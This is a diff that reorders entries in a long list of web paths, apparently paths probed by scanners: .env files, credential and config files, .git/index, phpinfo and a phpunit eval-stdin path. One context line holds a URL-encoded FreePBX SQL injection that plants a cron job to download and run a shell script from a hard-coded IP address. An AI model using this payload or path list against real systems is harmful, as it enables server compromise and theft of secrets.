@@ -50,8 +50,8 @@ site/.env
 test.php
 appsettings.json
 database.sql
-env
 mcp
+env
 credentials.json
 .env.testing
 application.yml
@@ -92,15 +92,15 @@ v1/.env
 application/.env
 secrets.yml
 sendgrid.env
+sse
 backup/.env
 config.env
 debug.log
-sse
 staging/.env
 dashboard/.env
+mcp/
 cms/.env
 error.log
-mcp/
 shop/.env
 .env.local.php
 info
@@ -132,6 +132,7 @@ phpinfo/
 system/.env
 _phpinfo=-1
 _url=.env
+api/mcp
 assets/.env
 assets/config.json
 demo/.env
@@ -144,7 +145,6 @@ store/.env
 .env.php.bak
 .env.sample.php
 API/.env
-api/mcp
 api/v2/.env
 apis/.env
 base/.env
@@ -257,10 +257,10 @@ api/
 index.html
 .env_
 .env.development.local
+openapi.json
 wp-config.php.old
 login.htm
 manage/account/login
-openapi.json
 admin/index.html
 remote/login
 .env.stage
@@ -287,9 +287,9 @@ icanhazip.com:443
 vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 .env_sample
 configuration.php
+phpmyadmin/
 Jenkinsfile
 aab9
-phpmyadmin/
 ws
 .docker/config.json
 .env.swp
@@ -298,13 +298,13 @@ RDWeb
 .env.sample
 .git/index
 .htaccess
+cgi-bin/home.tcl
 config/secrets.yml
+sitecore/login
+weblogin.cgi
 wp-config.php_
 .vscode/sftp.json
 HNAP1
-cgi-bin/home.tcl
-sitecore/login
-weblogin.cgi
 config/master.key
 doc/index.html
 docker/.env
@@ -899,6 +899,7 @@ index.php_option=com_ajax_plugin=helix3_format=json
 js/.env
 lab/.env
 lib/config.php
+llms.txt
 master/.env
 modules/faxnew/lang/
 new/.env.production
@@ -973,7 +974,6 @@ jquery-3.3.1.slim.min.js
 jquery-3.3.2.slim.min.js
 kylin/
 language/en-GB/en-GB.xml
-llms.txt
 local.settings.json
 login/livewire/update
 logs/error.log
@@ -4066,6 +4066,7 @@ admin/_
 admin/admin_phpinfo%2ephp4
 admin/adminer%2ephp
 admin/ajax.php_module=FreePBX%5Cmodules%5Cendpoint%5Cajax_command=model_template=x_model=model_brand=x%27+%3BINSERT+INTO+cron_jobs+%28modulename%2Cjobname%2Ccommand%2Cclass%2Cschedule%2Cmax_runtime%2Cenabled%2Cexecution_order%29+VALUES+%28%27sysadmin%27%2C%27bkcbwh%27%2C%27cd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+freepbx%27%2CNULL%2C%27%2A+%2A+%2A+%2A+%2A%27%2C30%2C1%2C1%29+--+
+admin/assets/images/support.png
 admin/auth.json
 admin/backend/.env
 admin/config
@@ -10847,7 +10848,6 @@ admin/.env_orig
 admin/.env_priv
 admin/.env_v=18e62111a4e619d9
 admin/api/v1/auth/init-password-hash
-admin/assets/images/support.png
 admin/auth/login
 admin/config/.env.prod
 admin/config_v=18e62111261de63a
